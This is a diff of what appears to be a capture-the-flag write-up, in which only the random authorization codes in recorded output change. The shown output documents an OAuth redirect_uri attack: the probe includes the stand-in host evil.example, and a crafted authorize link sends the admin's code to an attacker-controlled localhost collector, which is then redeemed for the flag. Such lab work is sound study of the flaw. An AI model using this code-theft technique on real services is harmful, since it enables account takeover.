@@ -124,12 +124,12 @@ done(find_flag(r.text))
 $ python3 solves/s37_oauth.py
 [*] Probe redirect_uri validation with OUR OWN provider account (player)
     http://evil.example/cb           -> 400 redirect_uri not allowed
-    http://localhost:5000/other      -> 302 http://localhost:5000/other?code=P6ookhMET3nRkTuu&state=
-    http://localhost:5001/collect    -> 302 http://localhost:5001/collect?code=q6hsfNo8QOVvMJfi&state=
+    http://localhost:5000/other      -> 302 http://localhost:5000/other?code=VuAJSUkR0RqEYAhd&state=
+    http://localhost:5001/collect    -> 302 http://localhost:5001/collect?code=Isr-Z9EvZ_ax3BVe&state=
 [*] Hostname 'localhost' is all that's checked: port and path are free -> our server is allowed
     malicious link: http://localhost:5000/oauth/provider/authorize?client_id=shop&redirect_uri=http%3A%2F%2Flocalhost%3A5001%2Fcollect&state=x
     bot: {'bot': 'visited'}
-    leaked: {'args': {'code': '-ZsovHqStKKOtoyl', 'state': 'x'}, 'body': '', 'path': '/collect?code=-ZsovHqStKKOtoyl&state=x'}
+    leaked: {'args': {'code': 'ZtDWNfTrCm5IaRSx', 'state': 'x'}, 'body': '', 'path': '/collect?code=ZtDWNfTrCm5IaRSx&state=x'}
 [*] Redeem the stolen code at the legitimate client callback
     callback: logged in to client as admin
     me: {'billing_token': 'FLAG{redirect_uri_host_check_only}', 'user': 'admin'}
@@ -174,10 +174,10 @@ Output of the verified run:
 ```text
 $ bash solves/s37_oauth.sh
 http://evil.example/cb         -> 400 
-http://localhost:5000/other    -> 302 http://localhost:5000/other?code=Fl1-aSnKNke3aqac&state=
-http://localhost:5001/collect  -> 302 http://localhost:5001/collect?code=l-J3DqVqCHry8De3&state=
+http://localhost:5000/other    -> 302 http://localhost:5000/other?code=Sy3blUHsILwr7Y1g&state=
+http://localhost:5001/collect  -> 302 http://localhost:5001/collect?code=as0HPT0CGd7Gxbw9&state=
 {"bot":"visited"}
-[*] leaked code: VzXpAmJQov5Aidv9
+[*] leaked code: bSFM7KiMSvb_mRuf
 logged in to client as admin
 {"billing_token":"FLAG{redirect_uri_host_check_only}","user":"admin"}
 
